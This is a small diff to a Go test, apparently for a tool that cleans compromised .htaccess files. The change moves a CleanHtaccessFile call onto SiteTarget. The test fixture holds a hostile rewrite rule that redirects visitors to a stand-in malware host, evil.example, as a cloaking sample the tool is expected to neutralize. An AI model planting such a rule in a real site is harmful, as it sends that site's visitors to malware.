@@ -182,7 +182,7 @@ func TestCleanHtaccessFileNeutralizesUACloak(t *testing.T) {
 		"RewriteRule ^(.*)$ http://evil.example/malware/$1 [L,R=302]\n"
 	path := writeHtaccess(t, dir, "site", body)
 
-	res := CleanHtaccessFile(path)
+	res := SiteTarget{}.CleanHtaccessFile(path)
 	if !res.Success {
 		t.Fatalf("Clean failed: %v", res.Error)
 	}
